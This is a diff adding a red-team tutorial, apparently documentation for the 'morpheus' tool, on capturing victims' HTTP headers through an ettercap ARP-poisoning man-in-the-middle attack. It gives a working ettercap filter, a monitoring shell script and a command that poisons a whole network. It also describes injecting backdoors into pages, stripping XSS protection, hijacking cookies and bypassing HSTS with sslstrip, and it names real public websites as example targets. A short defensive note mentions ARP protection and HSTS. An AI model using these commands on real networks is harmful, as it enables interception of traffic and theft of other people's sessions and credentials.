@@ -1,0 +1,158 @@
+<br />
+
+## Definition - What does HTTP Header mean?
+HTTP Headers are the name or value pairs that are displayed in the request and response messages of message headers for Hypertext Transfer Protocol (HTTP). Usually, the Header name and the values are separated by a single colon. HTTP Headers are an integral part of HTTP requests and responses. In simpler terms, HTTP Headers are the code that transfers data between a Web server and a browser.
+
+![pic](http://i64.tinypic.com/2vu109l.png)
+<br />
+
+## Why capture target HTTP tcp Headers?
+Some Headers influence how the browser works, like instructing the browser to no-cache (Cache-Control) the webpage into local cache, displays client and server ip address(s), domain names, dns records, target browser language accepted (Accept-Language), proxy's ip address(s), etc.. The User-Agente string also allow us to know the browser in use, is version, the operative system of target machine, etc.
+
+![pic](http://i66.tinypic.com/311x6kz.png)
+<br /><br />
+
+## In what scenario this kind of information its ussefull?
+This kind of information gathering pros-exploitation (before any exploitation technic be attempted) can be ussefull in provinding information about target browser version installed that could lead to one entry point into target system. Let's suppose target browser in use is Firefox/52.0 version, with that kind of information in our side, the attacker knows that target browser its vulnerable to all exploits for Firefox since version 52.0 untill Firefox current version 63.0.3, or simple provide one way to know what operative system does the target use, before sending a wrong payload arch to target and the agent does not get executed ..
+
+![pic](http://i66.tinypic.com/e98c2r.png)
+<br /><br />
+
+## How does morpheus tool actually captures target HTTP tcp Headers?
+Morpheus tool will use ettercap (backend appl) ARP poison to redirect target tcp traffic through our attacker machine (MITM).
+Then one ettercap filter (writen by me) will regex search inside captured packets for the Headers strings, present them in real time (as they are captured) into morpheus terminal windows and emmit one warning sound if any capture occours (if configurated). Finally stores all captures into attackers **../morpheus/logs** folder for later review.<br />
+![pic](http://i68.tinypic.com/mi185c.jpg)
+
+#### further reading:
+- [Norton security - what-is-a-man-in-the-middle-attack?](https://us.norton.com/internetsecurity-wifi-what-is-a-man-in-the-middle-attack.html)
+<br />
+
+## It is possible any kind of 'On The Fly' exploitation using morpheus?
+Yes... But **NOT** using morpheus 'HTTP tcp Header information gathering' module (the one that have trigger the written of this article).
+In some scenaries its possible (with the help of one ettercap filter) to capture target tcp packet before it arrives to target machine
+and inject backdoor's into [body] html tags, or instruct on-the-fly target browser to not use XSS protection mechanisms by using
+**replace() ettercap filter syntax** to replace the XSS Header value from protecting one user to turn that setting off.. Another scenario will be capture target's auth cookies and autenticate yourself into website beeing visited by cookie hijacking..
+![pic](http://i67.tinypic.com/n4jcq8.png)
+
+#### Some examples:
+- [cranklin - prank-hacking-your-co-workers-for-fun](https://cranklin.wordpress.com/2011/10/13/prank-hacking-your-co-workers-for-fun-2/)
+<br /><br />
+
+## It is possible to stop this kind of attacks from occouring?
+yes.. Using software that protects the ARP cache locally and prevents man-in-the-middle (MITM) attacks, or recent browser security
+mechanisms like HSTS or HTTPS_everywere (plug-in), etc. 'Can prevent this type of attacks from happening'.
+
+![pic](http://i68.tinypic.com/zwar08.jpg)
+<br />
+
+## Can this technics be reproduced under HTTPS?
+yes.. with the help of external programs like: sslstrip+ (by Leonardo Nve) that has the ability to bypass HSTS browser secure mechanisms and capture/decode HTTPS traffic through a proxy (dns2proxy can be used for that purpose), Or MITMF framework. But morpheus by default did NOT have implemented this kind of technics..
+
+---
+
+<br /><br /><br />
+
+## Step-By-Step how to use morpheus to capture HTTP tcp Headers
+![pic](http://i65.tinypic.com/2hyuh3n.jpg)
+
+<br /><br /><br />
+
+## Reverse enginnering morpheus module
+- **The filter ( /root/morpheus/filters/IG.eft )**<br />
+https://github.com/r00t-3xp10it/morpheus/blob/master/filters/IG.eft
+
+      # if ip.source = target ip addr (from source ip)
+      if (ip.src == '192.168.1.71') {
+
+        # if ip.protocol = tcp AND tcp.destination = port 80 OR tcp.source = port 80
+        if (ip.proto == TCP && tcp.dst == 80 || tcp.src == 80) {
+          msg("[morpheus] host:192.168.1.71   [ ⊶  ]  port:80   [tcp] http ☆");
+
+            # regex search for the string: Host inside tcp packets
+            if (regex(DECODED.data, ".*Host.*")) {
+              msg("\n[morpheus] host:192.168.1.71   header:found");
+              msg("[morpheus] | status  : Target tcp header detected");
+              msg("[morpheus] |_ header : Host string found ✔\n");
+
+              # ettercap API to write data into logfile
+              log(DECODED.data, "./IG.log");
+           }
+        }
+      }
+
+- **Compiling filter to be used in ettercap**
+
+      etterfilter /root/IG.eft -o /root/IG.ef
+
+- **The auxiliary script ( /root/morpheus/bin/IG.sh )**<br />
+https://github.com/r00t-3xp10it/morpheus/blob/master/bin/IG.sh
+
+      #!/bin/sh
+      echo -n "Be alerted by a BEEP in every <header> capture? (y/n):";read op
+      if [ $op = "y" ] || [ $op = "yes" ]; then
+        OGG=`locate .ogg | grep "default/alerts" | head -3 | tail -1`
+        warn=yes
+      else
+        warn=no
+      fi
+
+      # Start of the loop function ..
+      # For evertime IG.log its written it will trigger warnings and displays.
+      while :
+      do
+
+      # check for logfile presence to trigger displays ..
+      if [ -e /root/IG.log ]; then
+        hour=`date | awk {'print $4,$5,$6'}`
+        echo "" && echo "Tcp header capture"
+        echo "Hour/Time: $hour"
+
+        # Play alert sound (paplay) settings ..
+        if [ $warn = "yes" ]; then
+          paplay $OGG
+        fi
+
+        # Parsing captured data from IG.log file ..
+        HST=`cat /root/IG.log | egrep -m 1 "Host:" | awk {'print $2'}` > /dev/nul 2>&1
+        # Print OnScreen headers captured ..
+        sleep 0.8
+        echo "------------------------------------------------"
+        echo "Host                : $HST"
+        echo "------------------------------------------------"
+
+        # delete temp logfile to trigger new alerts and displays
+        rm -f /root/IG.log > /dev/nul 2>&1
+        sleep 1.3
+        fi
+
+      # end loop
+      done
+      exit
+
+<br />
+
+- **[Morpheus.sh] Ettercap ARP-poison + filter (IG.eft) + auxiliary (IG.sh)**
+
+      xterm -T "Morpheus - http tcp header info gathering" -geometry 109x27 -e "cd /root && ./IG.sh" & ettercap -T -Q -i wlan0 -F /root/IG.ef -M ARP /// ///
+
+<br />
+
+- **how to use your browser search engine (google) to find HTTP websites?**..
+
+      ìnurl:http://
+
+#### Some examples:
+- http://apple.com.fi/pt/
+- http://www.cm-lisboa.pt/
+- http://www.payshop.com/
+- http://www.carris.pt/pt/carreiras/
+- http://www.portaldasfinancas.gov.pt/at/html/index.html
+
+<br /><br />
+
+---
+
+## SuspiciousShellActivity - RedTeam @2018
+#### Special Thanks: shanty damayanti (help with the article, video tutorial and testings)
+
+      
